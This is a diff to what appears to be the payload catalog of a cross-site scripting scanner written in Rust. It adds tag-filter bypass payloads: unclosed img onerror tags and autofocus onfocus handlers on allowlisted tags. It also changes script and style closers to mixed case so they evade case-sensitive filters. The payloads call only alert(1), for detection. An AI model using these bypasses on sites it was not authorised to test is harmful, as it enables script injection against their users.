@@ -78,6 +78,24 @@ const SUB_FILTER_DOUBLED_SHAPES: &[&str] = &[
     "<<img class={CLASS} src=x onerror=alert(1)>>",
 ];
 
+/// Shapes for filters that work on whole tags rather than on characters — see
+/// [`tag_filter_payloads`]. The marker leads the attributes, so a filter or page
+/// that mangles the end of the payload leaves it intact.
+const TAG_FILTER_SHAPES: &[&str] = &[
+    // Never closed: a tag stripper such as `<[^>]*>` (the usual one-liner in JS,
+    // Python and Ruby) needs a `>` to match. The next `>` of the page closes the
+    // tag, and `//` comments out what the handler value picks up on the way.
+    "<img class={CLASS} src=x onerror=alert(1)//",
+    // An allowlist that keeps formatting tags with whatever attributes they
+    // carry: PHP `strip_tags($v, '<b><i>')` and the negative-lookahead regexes
+    // modelled on it. `<b>` is in most of them, and alone it comes back whole,
+    // which the cheaper reflection phase can confirm.
+    "<b class={CLASS} onfocus=alert(1) autofocus tabindex=1>",
+    // The other usual entries in one request: the filter drops the tags it does
+    // not know and keeps the rest.
+    "<a class={CLASS} onfocus=alert(1) autofocus tabindex=1><p class={CLASS} onfocus=alert(1) autofocus tabindex=1><i class={CLASS} onfocus=alert(1) autofocus tabindex=1><u class={CLASS} onfocus=alert(1) autofocus tabindex=1><strong class={CLASS} onfocus=alert(1) autofocus tabindex=1><em class={CLASS} onfocus=alert(1) autofocus tabindex=1><span class={CLASS} onfocus=alert(1) autofocus tabindex=1>",
+];
+
 /// What a parameter's server-side filter permits.
 struct FilterProfile<'a> {
     invalid: &'a [char],
@@ -115,6 +133,10 @@ impl<'a> FilterProfile<'a> {
 // escape: `${{JS}}` is the six literal characters `$ { { J S } }`, and
 // `replace("{JS}", "alert(1)")` rewrites the inner `{JS}` to yield the template
 // literal interpolation `${alert(1)}`.
+//
+// The closers of raw-text elements (`</scRipt>`, `</stYle>`) are mixed case: a
+// literal lowercase match is a common filter (`s.replace("</script>", "<\\/script>")`
+// around JSON in a page) and any other filter treats both the same.
 
 /// HTML text / element-content context: a tag must be injected, which needs
 /// `<` and `>`. When those are filtered every candidate here is dropped and the
@@ -254,7 +276,7 @@ const JS_SQ_TEMPLATES: &[&str] = &[
     "'+{JS}+'",
     "');{JS}//",
     "'}};{JS};'",
-    "</script><svg onload={JS} class={CLASS}>",
+    "</scRipt><svg onload={JS} class={CLASS}>",
 ];
 
 /// Double-quoted JavaScript string literal (mirror of [`JS_SQ_TEMPLATES`]).
@@ -264,7 +286,7 @@ const JS_DQ_TEMPLATES: &[&str] = &[
     "\"+{JS}+\"",
     "\");{JS}//",
     "\"}};{JS};\"",
-    "</script><svg onload={JS} class={CLASS}>",
+    "</scRipt><svg onload={JS} class={CLASS}>",
 ];
 
 /// JavaScript template literal (backtick string): `${expr}` evaluates without
@@ -273,7 +295,7 @@ const JS_BACKTICK_TEMPLATES: &[&str] = &[
     "${{JS}}",
     "`;{JS}//",
     "`-{JS}-`",
-    "</script><svg onload={JS} class={CLASS}>",
+    "</scRipt><svg onload={JS} class={CLASS}>",
 ];
 
 /// Inside a JavaScript block comment.
@@ -281,7 +303,7 @@ const JS_COMMENT_TEMPLATES: &[&str] = &[
     "*/{JS}/*",
     "*/{JS}//",
     "\n{JS}\n",
-    "</script><svg onload={JS} class={CLASS}>",
+    "</scRipt><svg onload={JS} class={CLASS}>",
 ];
 
 /// Raw JavaScript context (e.g. `var x = INJECT;`): no string to break out of.
@@ -297,26 +319,26 @@ const JS_RAW_TEMPLATES: &[&str] = &[
     ";{JS}//",
     "/;{JS}//",
     "/;{JS};/",
-    "</script><svg onload={JS} class={CLASS}>",
+    "</scRipt><svg onload={JS} class={CLASS}>",
 ];
 
 /// CSS context with no string delimiter (`<style>…INJECT…</style>`).
 const CSS_PLAIN_TEMPLATES: &[&str] = &[
-    "</style><svg onload={JS} class={CLASS}>",
-    "</style><img src=x onerror={JS} class={CLASS}>",
-    "}</style><svg onload={JS} class={CLASS}>",
+    "</stYle><svg onload={JS} class={CLASS}>",
+    "</stYle><img src=x onerror={JS} class={CLASS}>",
+    "}</stYle><svg onload={JS} class={CLASS}>",
 ];
 
 /// CSS context inside a single-quoted value.
 const CSS_SQ_TEMPLATES: &[&str] = &[
-    "');}</style><svg onload={JS} class={CLASS}>",
-    "</style><svg onload={JS} class={CLASS}>",
+    "');}</stYle><svg onload={JS} class={CLASS}>",
+    "</stYle><svg onload={JS} class={CLASS}>",
 ];
 
 /// CSS context inside a double-quoted value.
 const CSS_DQ_TEMPLATES: &[&str] = &[
-    "\");}</style><svg onload={JS} class={CLASS}>",
-    "</style><svg onload={JS} class={CLASS}>",
+    "\");}</stYle><svg onload={JS} class={CLASS}>",
+    "</stYle><svg onload={JS} class={CLASS}>",
 ];
 
 /// Pick the candidate template set for `context`, ordered by descending
@@ -607,6 +629,45 @@ pub(crate) fn sub_filter_doubled_payloads(context: &InjectionContext) -> Vec<Str
 /// cleanly identifies the shape without a sentinel shared across modules.
 pub(crate) fn is_sub_filter_doubled_bypass(payload: &str) -> bool {
     payload.starts_with("<<")
+}
+
+/// Payloads for a filter that removes whole tags ([`TAG_FILTER_SHAPES`]).
+///
+/// The bulk probe cannot tell such a filter from a character filter: its lone
+/// `<>` is a complete tag to `<[^>]*>`, so `<` and `>` read as blocked although
+/// an unterminated tag passes. So these go into both catalogs whatever the probe
+/// said, and the raw-angle prune keeps them via [`is_tag_filter_bypass`].
+///
+/// They sit right behind the plain shapes: an unfiltered parameter verifies
+/// before them, and an escaping one spends its early-exit budget on them instead
+/// of on later payloads. A filter that also removes unterminated tags, or the
+/// attributes, leaves no marker element to verify.
+pub(crate) fn tag_filter_payloads(context: &InjectionContext) -> Vec<String> {
+    let InjectionContext::Html(delim) = context else {
+        return Vec::new();
+    };
+    let lead = match delim {
+        Some(DelimiterType::Comment) => "-->",
+        _ => "",
+    };
+    TAG_FILTER_SHAPES
+        .iter()
+        .map(|shape| format!("{lead}{}", crate::scanning::markers::fill_markers(shape)))
+        .collect()
+}
+
+/// Whether `payload` is one of [`tag_filter_payloads`]. Compared up to the
+/// handler call, which `--custom-alert-value` rewrites.
+pub(crate) fn is_tag_filter_bypass(payload: &str) -> bool {
+    static LEADS: std::sync::LazyLock<Vec<String>> = std::sync::LazyLock::new(|| {
+        TAG_FILTER_SHAPES
+            .iter()
+            .filter_map(|shape| shape.split_once("alert("))
+            .map(|(lead, _)| crate::scanning::markers::fill_markers(lead))
+            .collect()
+    });
+    let payload = payload.strip_prefix("-->").unwrap_or(payload);
+    LEADS.iter().any(|lead| payload.starts_with(lead.as_str()))
 }
 
 #[cfg(test)]
